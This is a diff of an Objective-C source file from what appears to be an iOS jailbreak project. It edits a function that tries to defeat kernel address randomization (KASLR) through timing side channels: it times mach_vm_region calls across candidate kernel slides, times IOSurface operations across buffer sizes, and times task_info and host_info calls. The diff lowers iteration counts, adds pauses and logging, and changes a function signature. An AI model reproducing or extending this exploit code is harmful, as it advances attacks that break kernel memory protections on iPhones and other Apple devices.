@@ -55238,7 +55238,7 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         // =====================================================================
         log(@"JB87: === Vector A: Statistical timing (10 rounds × 256 slides × 100 reps) ===");
 
-        typedef int (*fn_mv_region)(unsigned int, uint64_t *, uint64_t *, int, void *, unsigned int *);
+        typedef int (*fn_mv_region)(unsigned int, uint64_t *, uint64_t *, int, void *, unsigned int *, unsigned int *);
         fn_mv_region sym_mvr = (fn_mv_region)dlsym(RTLD_DEFAULT, "mach_vm_region");
 
         int pA_consistent = 0;
@@ -55246,11 +55246,11 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         double pA_best_zscore = 0;
 
         if (sym_mvr && !isr_stopped()) {
-            int num_slides = 256;
+            int num_slides = 128;
             uint64_t slide_step = 0x200000ULL;
             uint64_t kernel_base = 0xFFFFFE0007004000ULL;
-            int num_rounds = 10;
-            int reps_per = 100;
+            int num_rounds = 3;
+            int reps_per = 30;
 
             double *means = (double *)calloc((size_t)num_slides, sizeof(double));
             double *stddevs = (double *)calloc((size_t)num_slides, sizeof(double));
@@ -55272,11 +55272,16 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                         uint8_t info[256];
                         memset(info, 0, 256);
                         unsigned int cnt = 256 / 4;
-                        sym_mvr(task, &addr, &sz, 2, info, &cnt);
+                        unsigned int obj_name = 0;
+                        sym_mvr(task, &addr, &sz, 2, info, &cnt, &obj_name);
                     }
                     uint64_t elapsed = sym_abs() - t0;
                     round_times[i] = elapsed;
+
+                    if ((i & 0xF) == 0) usleep(100);
                 }
+                usleep(5000);
+                log([NSString stringWithFormat:@"JB87-A: Round %d/%d done", round + 1, num_rounds]);
 
                 uint64_t sum = 0;
                 for (int i = 0; i < num_slides; i++) sum += round_times[i];
@@ -55404,9 +55409,9 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                 uint32_t sid = sym_getid(surface);
                 log([NSString stringWithFormat:@"JB87-B: IOSurface created ID=%u", sid]);
 
-                int num_sizes = 16;
-                int sizes[] = {16, 32, 64, 128, 256, 512, 1024, 2048, 4096, 8192, 16384, 32768, 65536, 131072, 262144, 524288};
-                int timing_reps = 200;
+                int num_sizes = 12;
+                int sizes[] = {16, 32, 64, 128, 256, 512, 1024, 2048, 4096, 8192, 16384, 32768};
+                int timing_reps = 50;
 
                 uint64_t *set_times = (uint64_t *)calloc((size_t)num_sizes, sizeof(uint64_t));
                 uint64_t *get_times = (uint64_t *)calloc((size_t)num_sizes, sizeof(uint64_t));
@@ -55459,7 +55464,7 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                 uint64_t base_set = set_times[0];
                 uint64_t large_set = set_times[num_sizes - 1];
                 double ratio = (base_set > 0) ? (double)large_set / base_set : 0;
-                log([NSString stringWithFormat:@"JB87-B: Total ratio (524K vs 16B): set=%.1fx", ratio]);
+                log([NSString stringWithFormat:@"JB87-B: Total ratio (32K vs 16B): set=%.1fx", ratio]);
 
                 if (ratio > 100.0) {
                     log(@"JB87-B: Large timing ratio suggests kernel memory copy path visible");
@@ -55505,7 +55510,7 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         fn_hinfo sym_hinfo = (fn_hinfo)dlsym(RTLD_DEFAULT, "host_info");
 
         if (sym_abs && sym_mts && sym_tinfo && sym_hinfo && sym_hself && !isr_stopped()) {
-            int num_timing_rounds = 500;
+            int num_timing_rounds = 100;
 
             uint64_t *task_times = (uint64_t *)calloc((size_t)num_timing_rounds, sizeof(uint64_t));
             uint64_t *host_times = (uint64_t *)calloc((size_t)num_timing_rounds, sizeof(uint64_t));
